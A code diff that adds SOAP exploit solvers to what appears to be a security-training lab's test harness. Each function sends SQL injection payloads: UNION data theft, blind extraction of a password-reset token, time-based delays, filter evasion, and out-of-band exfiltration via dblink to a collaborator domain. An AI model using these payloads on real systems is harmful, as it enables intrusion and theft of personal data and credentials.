@@ -305,6 +305,110 @@ def x_rest09(env, c, inst, mode):
     c.get(url + "/suggestions", headers=auth)
 
 
+# ---------------------------------------------------------------------- API labs: SOAP (the supplier services)
+SOAP11 = "http://schemas.xmlsoap.org/soap/envelope/"
+SOAP12 = "http://www.w3.org/2003/05/soap-envelope"
+INV = "urn:nexamart:supplier:inventory:2024"
+REP = "urn:nexamart:supplier:replenishment:2024"
+WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+
+
+def wsse(nonce: str | None = None) -> str:
+    """A WS-Security header for the sandbox supplier account, with a fresh nonce unless one is given."""
+    import base64
+    import os
+
+    nonce = nonce or base64.b64encode(os.urandom(16)).decode()
+    return ("<soap:Header><wsse:Security><wsse:UsernameToken><wsse:Username>sandbox.supplier</wsse:Username>"
+            f"<wsse:Password>NxSandbox-2024</wsse:Password><wsse:Nonce>{nonce}</wsse:Nonce>"
+            "</wsse:UsernameToken></wsse:Security></soap:Header>")
+
+
+def soap(c, service: str, action: str, body: str, header: str = ""):
+    """A SOAP 1.1 request as the walkthroughs send it."""
+    ns = INV if service == "InventoryService" else REP
+    env = (f'<soap:Envelope xmlns:soap="{SOAP11}" xmlns:inv="{INV}" xmlns:rep="{REP}" xmlns:wsse="{WSSE}">'
+           f"{header}<soap:Body>{body}</soap:Body></soap:Envelope>")
+    return c.post(f"/soap/{service}", data=env.encode(),
+                  headers={"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{action}"'})
+
+
+def x_soap01(env, c, inst, mode):
+    soap(c, "InventoryService", "GetStoreStock",
+         "<inv:GetStoreStock><inv:storeCode>x' OR 1=1-- -</inv:storeCode></inv:GetStoreStock>")
+
+
+def x_soap02(env, c, inst, mode):
+    marker = inst["secrets"]["marker"]
+    soap(c, "InventoryService", "SearchArchive",
+         f"<inv:Search><inv:term>zzz' UNION SELECT '{marker}',NULL,NULL--</inv:term></inv:Search>")
+
+
+def x_soap03(env, c, inst, mode):
+    body = "<inv:ListCatalogue><inv:category>x' OR 1=1-- -</inv:category></inv:ListCatalogue>"
+    assert b"does not match the schema" in soap(c, "InventoryService", "ListCatalogue", body).data  # 1.1 is checked
+    env12 = (f'<env:Envelope xmlns:env="{SOAP12}" xmlns:inv="{INV}"><env:Body>{body}</env:Body></env:Envelope>')
+    c.post("/soap/InventoryService", data=env12.encode(),
+           headers={"Content-Type": f'application/soap+xml; charset=utf-8; action="{INV}#ListCatalogue"'})
+
+
+def x_soap04(env, c, inst, mode):
+    soap(c, "ReplenishmentService", "GetReplenishmentPlan",
+         "<rep:GetReplenishmentPlan><rep:storeCode>x' OR 1=CONVERT(int, SYSTEM_USER)--</rep:storeCode>"
+         "</rep:GetReplenishmentPlan>", wsse())
+
+
+def x_soap05(env, c, inst, mode):
+    soap(c, "InventoryService", "FindProducts",
+         "<inv:FindProducts><inv:criteria><inv:priceRange><inv:min>0</inv:min><inv:max>100 UNION SELECT "
+         "NULL,CONCAT_WS(':',email,phone),NULL,NULL FROM users WHERE last_name='Whitfield'-- -</inv:max>"
+         "</inv:priceRange></inv:criteria></inv:FindProducts>")
+
+
+def x_soap06(env, c, inst, mode):
+    query = "SEL<![CDATA[]]>ECT token FROM password_resets WHERE user_id=1 AND used_at IS NULL LIMIT 1"
+
+    def available(cond: str) -> bool:
+        r = soap(c, "InventoryService", "CheckAvailability",
+                 f"<inv:CheckAvailability><inv:sku>AUD-10013&#x27; AND {cond}-&#x2D;</inv:sku></inv:CheckAvailability>")
+        return b"<inv:available>true</inv:available>" in r.data
+
+    raw = soap(c, "InventoryService", "CheckAvailability",
+               "<inv:CheckAvailability><inv:sku>AUD-10013' AND 1=1--</inv:sku></inv:CheckAvailability>")
+    assert b"input filter" in raw.data  # the raw quote never reaches the service
+    if not available("1=1") or available("1=2"):
+        return  # no Boolean oracle (the secure query binds the SKU)
+
+    def oracle(pos, mid):
+        return available(f"ASCII(SUBSTRING(({query}),{pos},1))&gt;{mid}")
+
+    takeover(env, "SOAP-06", extract(oracle), mode)
+
+
+def x_soap07(env, c, inst, mode):
+    import base64
+
+    nonce = base64.b64encode(b"x' UNION SELECT SLEEP(6)-- -").decode()
+    soap(c, "ReplenishmentService", "GetReplenishmentPlan",
+         "<rep:GetReplenishmentPlan><rep:storeCode>BOS-SEA</rep:storeCode></rep:GetReplenishmentPlan>", wsse(nonce))
+
+
+def x_soap08(env, c, inst, mode):
+    domain = inst["secrets"]["collab_domain"]
+    ref = (f"x'; SELECT dblink_connect('host='||{TOKEN_SQL}||'.{domain} user=a password=a dbname=a')--")
+    r = soap(c, "ReplenishmentService", "ConfirmShipment",
+             '<rep:ConfirmShipment xmlns:ext="urn:nexamart:supplier:ext:2024"><rep:poNumber>PO-1002</rep:poNumber>'
+             "<rep:storeCode>BOS-SEA</rep:storeCode><rep:sku>AUD-10013</rep:sku><rep:quantity>12</rep:quantity>"
+             f"<ext:trackingRef>{ref}</ext:trackingRef></rep:ConfirmShipment>", wsse())
+    assert b"<rep:trackingSubscribed>true</rep:trackingSubscribed>" in r.data
+    deadline = time.monotonic() + 20
+    ac = env.academy.test_client()
+    while time.monotonic() < deadline:
+        time.sleep(1.5)
+        if ac.get(f"/labs/{inst['lab_id']}/status.json").get_json()["solved"]:
+            return
+
+
 EXPLOITS = {
     "WHR-01": x_whr01, "WHR-02": x_whr02, "WHR-03": x_whr03, "WHR-04": x_whr04, "WHR-05": x_whr05,
     "UNI-01": x_uni01, "UNI-02": x_uni02, "UNI-03": x_uni03, "UNI-04": x_uni04, "UNI-05": x_uni05,
@@ -313,6 +417,8 @@ EXPLOITS = {
     "SQL-01": x_sql01, "MSS-01": x_mss01, "MSS-02": x_mss02,
     "REST-01": x_rest01, "REST-02": x_rest02, "REST-03": x_rest03, "REST-04": x_rest04, "REST-05": x_rest05,
     "REST-06": x_rest06, "REST-07": x_rest07, "REST-08": x_rest08, "REST-09": x_rest09,
+    "SOAP-01": x_soap01, "SOAP-02": x_soap02, "SOAP-03": x_soap03, "SOAP-04": x_soap04, "SOAP-05": x_soap05,
+    "SOAP-06": x_soap06, "SOAP-07": x_soap07, "SOAP-08": x_soap08,
 }
 
 
